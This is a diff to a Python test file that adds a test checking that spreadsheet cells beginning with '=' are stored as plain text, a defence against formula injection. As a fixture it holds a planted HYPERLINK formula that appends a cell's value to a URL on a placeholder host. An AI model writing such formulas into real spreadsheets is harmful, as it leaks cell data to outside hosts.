@@ -39,6 +39,22 @@ def test_spreadsheet_ops_into_a_folder_uses_a_default_name(tmp_path):
     assert "Spreadsheet.xlsx" in spreadsheet
 
 
+def test_spreadsheet_cells_starting_with_equals_are_saved_as_text(tmp_path):
+    # Rows often carry text Harbor read (an email subject, a message): a leading
+    # "=" must not become a live formula, nor an invalid one Excel drops on repair.
+    import openpyxl
+    planted = '=HYPERLINK("http://example.invalid/?"&A1,"Open")'
+    out = doc_tools.spreadsheet_ops(str(tmp_path / "mail.xlsx"), ["Sender", "=Subject"],
+                                    [["Pat", planted], ["Lee", "==> follow up"], ["Kim", 42]])
+    assert out.startswith("Created mail.xlsx (3 row(s))"), out
+    ws = openpyxl.load_workbook(str(tmp_path / "mail.xlsx")).active
+    cells = {c.coordinate: (c.data_type, c.value) for row in ws.iter_rows() for c in row}
+    assert cells["B1"] == ("s", "=Subject")
+    assert cells["B2"] == ("s", planted)
+    assert cells["B3"] == ("s", "==> follow up")
+    assert cells["A2"] == ("s", "Pat") and cells["B4"] == ("n", 42)
+
+
 @pytest.mark.parametrize("name", ["Notes for Dr. Kim", "Plan v2.1 draft", "Release 1.2"])
 def test_a_dot_inside_a_name_without_an_extension_keeps_the_whole_name(tmp_path, name):
     out = doc_tools.write_document(str(tmp_path / name), "Synthetic", ["one"])
